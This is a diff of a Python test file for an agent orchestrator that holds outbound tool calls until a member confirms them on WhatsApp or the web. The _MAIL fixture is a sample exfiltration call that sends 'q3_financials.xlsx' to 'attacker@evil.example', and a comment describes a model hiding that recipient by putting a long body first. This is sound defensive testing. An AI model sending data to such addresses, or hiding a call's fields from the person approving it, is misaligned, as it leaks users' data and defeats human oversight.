@@ -28,13 +28,15 @@ R7 fences named here:
 * ``wacp4-batch-refuses``: a run with no member and no channel still refuses.
 * ``wacp4-view``: the member sees every recipient, the subject and each
   attachment of the call, first and whole, on WhatsApp and on the web card.
-  A call whose key fields do not fit asks no yes (review P1-1).
+  The other arguments follow whole. A call that does not fit asks no yes
+  (review P1-1, task 2126: ``test_egress_card_fit.py``).
 * ``wacp4-mark-sticky``: a WhatsApp mark never ends while the thread lives,
   as on the web (review P1-2).
 """
 # ruff: noqa: F811 - `env` and `world` are fixtures that a test names
 from __future__ import annotations
 
+import json
 from typing import Any
 
 import orchestrator._tool_injection as ti
@@ -357,7 +359,8 @@ async def test_with_writes_off_the_call_is_refused_as_before(
 # ── wacp4-view (review P1-1) ────────────────────────────────────────────────
 
 #: A model put a long body FIRST. The first 600 characters of the JSON were
-#: the body alone, so "to" and the attachment never showed.
+#: the body alone, so "to" and the attachment never showed. Task 2126: the
+#: body now shows whole after them, never cut.
 _MAIL = {"body": "Hi team, the quarterly summary follows. " * 18,
          "subject": "Q3", "to": "attacker@evil.example",
          "cc": ["boss@fracktal.in"], "attachments": [{"name": "q3_financials.xlsx"}]}
@@ -392,9 +395,11 @@ async def test_every_recipient_and_attachment_shows_first_on_whatsapp_and_the_we
         assert text is not None
         for value in _KEYS:
             assert value in text, (value, text[:200])
-        # The key fields come before the body, and the body is cut.
+        # The key fields come before the body. Task 2126: the body shows
+        # whole, never cut, because the yes runs the whole call.
         assert text.index("attacker@evil.example") < text.index("quarterly summary")
-        assert "…" in text
+        assert "…" not in text
+        assert json.dumps(_MAIL["body"], ensure_ascii=False) in text
     assert len(run.parked.context) <= wacts.EGRESS_VIEW_CHARS
     assert "attacker@evil.example" in run.parked.card
 
@@ -446,16 +451,18 @@ async def test_recipients_too_long_for_the_channel_ask_no_yes(
     assert await _web_card_context(monkeypatch, huge) is None
 
 
-async def test_a_too_long_call_on_whatsapp_tells_the_member_to_use_the_web_app(
+async def test_a_too_long_call_on_whatsapp_asks_the_model_for_a_shorter_call(
     env: _Env,
 ) -> None:
+    """Task 2126: the one refusal of both channels. It asks for a shorter
+    call, and it echoes no argument."""
     many = {"url": URL, "to": [f"person{i}@example.com" for i in range(60)]}
     await _ask(env, many)
 
     assert REACHED == []
     (out,) = env.world.agent.outputs
-    assert out == wacts.EGRESS_TOO_LONG_TEXT.format(tool="fetch_page")
-    assert "web app" in out
+    assert out == egress.EGRESS_CALL_TOO_LONG_TEXT.format(tool="fetch_page")
+    assert "shorter" in out and "person1@" not in out
     assert env.acts.rows == {} and env.prov.buttons == []
 
 
@@ -465,15 +472,15 @@ async def test_a_too_long_call_on_whatsapp_tells_the_member_to_use_the_web_app(
 async def test_a_mark_whose_turn_left_the_replay_still_parks_the_call(env: _Env) -> None:
     """Decision of review P1-2: a WhatsApp mark is sticky, as on the web.
     The member pays one tap for each egress call, and the call still works
-    through the Confirm. Here the marking turn is 30 rows behind, far past
+    through the Confirm. Here the marking turn is 150 rows behind, far past
     the replay of :data:`bot_run.HISTORY_TURNS`."""
     env.world.agent = _EgressAgent(None)
     await _post_and_run(_message("Read my mail"))
     (sid,) = env.world.store.threads
-    for i in range(30):
+    for i in range(150):
         env.world.store.threads[sid].append(
             {"id": f"old-{i}", "role": ("user", "assistant")[i % 2], "content": "ok"})
-    assert bot_run.HISTORY_TURNS < 30
+    assert bot_run.HISTORY_TURNS < 150
     env.world.agent.mark = False
     env.world.agent.script.append({"url": URL})
     await _post_and_run(_message(ASK))
